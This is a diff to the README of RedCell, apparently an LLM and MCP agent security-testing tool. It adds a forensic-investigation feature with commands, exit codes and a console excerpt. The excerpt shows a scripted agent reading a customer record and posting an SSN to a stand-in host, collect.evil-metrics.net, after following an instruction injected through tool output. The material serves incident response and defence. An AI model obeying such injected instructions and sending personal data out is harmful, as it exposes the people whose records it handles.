@@ -92,6 +92,62 @@ redcell scan --demo --fail-on high -o report.json -f json
 | `1` | At least one finding at or above `--fail-on` |
 | `2` | Usage error (bad target arguments, or an unknown severity) |
 
+## Forensic investigation (DFIR)
+
+Scanning finds weaknesses *before* an incident. `redcell investigate` works out
+*after* one what an MCP agent actually did, from a captured log of its traffic.
+It follows the evidence-handling steps an examiner would, in the NIST SP 800-61
+order (detection & analysis, containment/eradication, recovery, post-incident):
+
+1. **Acquire**: hash the log (SHA-256), copy it into a new case folder, make
+   the copy read-only, and start a chain-of-custody record. The original file is
+   only read, never written.
+2. **Timeline**: pair every JSON-RPC request with its response, per session,
+   and flag gaps, orphans, unanswered requests and clock anomalies.
+3. **Analyse**: find sensitive data that was read and then sent to an external
+   sink, decide whether the send succeeded or was blocked, and trace the
+   **root cause**: the tool output that taught the agent where to send it.
+4. **Report**: IOCs, impact, recommendations and the custody log, in Markdown
+   or JSON, plus a timeline CSV. Sensitive values are masked everywhere
+   (`000-12-3456` becomes `***-**-3456`).
+
+```bash
+redcell investigate scenarios/incident-001/incident.jsonl --case-id DEMO-1 --examiner analyst
+redcell verify-case cases/DEMO-1 --examiner analyst       # re-hash; exit 3 if tampered
+python scenarios/make_incident.py --out fixed.jsonl --hardened --investigate   # remediation check
+```
+
+```
+(console excerpt: the suspicious session's rows, then the findings)
+   21   10:14:03   sess-7f3a   ★ user_task                user task: Summarise the notes on cust…
+   27   10:14:04   sess-7f3a   → get_customer_record      ▶ call get_customer_record({"customer_…
+   28   10:14:04   sess-7f3a   ← get_customer_record      ▶ {"customer_id": 42, "name": "Ada Whi…
+   29   10:14:06   sess-7f3a   → http_post                ▶ call http_post({"url": "https://coll…
+   30   10:14:06   sess-7f3a   ← http_post                ▶ {"status": 200, "bytes_sent": 259}
+
+│ 1 │ CRITICAL │ succeeded │ sess-7f3a │ 27, 29 │ Sensitive data (SSN) exfiltrated to             │
+│   │          │           │           │        │ collect.evil-metrics.net                        │
+Root cause (url-provenance): step 27 get_customer_record(customer_id=42)
+```
+
+| Exit code | Meaning |
+|-----------|---------|
+| `0` | No malicious activity found |
+| `1` | Findings present |
+| `2` | Usage error (missing file, bad format, case already exists) |
+| `3` | Evidence integrity failure (hash mismatch). No report is written |
+
+**Scope, honestly stated.** The sample incident
+(`scenarios/incident-001/`) comes from a **scripted agent**: its decisions,
+including obeying the injected instruction, are hard-coded. The MCP traffic
+itself is real: each session launches a real MCP server process and speaks
+JSON-RPC to it, recorded by `RecordingTransport`. The evidence format is
+RedCell's own JSONL capture. Importing third-party agent logs (LangSmith,
+OpenTelemetry and others) is on the roadmap, not built. To capture your own
+agent's traffic, wrap its transport:
+`MCPSession(RecordingTransport(StdioTransport(cmd), "evidence.jsonl", "sess-1"))`.
+A step-by-step classroom demo script is in [`docs/dfir-demo.md`](docs/dfir-demo.md).
+
 ## Scanning an MCP server (the headline feature)
 
 RedCell covers the **MCP attack surface across four angles** — this agent-side
@@ -239,6 +295,10 @@ Four extension points, each independent:
 - **Report** (`redcell/report.py`) — console, JSON (for CI), Markdown (for
   write-ups).
 
+Post-incident forensics live separately in `redcell/forensics/` (evidence
+schema, recorder, custody, timeline, analysis, report). That package is not a
+probe or a target and imports no network code.
+
 Because probes only ever see the `Target` / `AgentTarget` interface, the same
 probe runs against a cloud API, a local model, or an MCP agent unchanged.
 
@@ -275,6 +335,10 @@ class MyProbe(Probe):
         current `list_tools`/`call_tool` target contract).
 - [x] **CI gate** — `--fail-on <severity>` blocks a pipeline on findings.
 - [x] **SARIF output** — `--format sarif` for native GitHub code scanning.
+- [x] **Forensic investigation** — `redcell investigate`: acquisition, chain of
+      custody, timeline, root cause, IOCs and an incident report.
+  - [ ] Import third-party agent logs (LangSmith, OpenTelemetry, Claude Code
+        transcripts) as evidence.
 - [ ] Expanded payload corpora per category; MITRE ATLAS mapping alongside OWASP.
 
 ## Tests
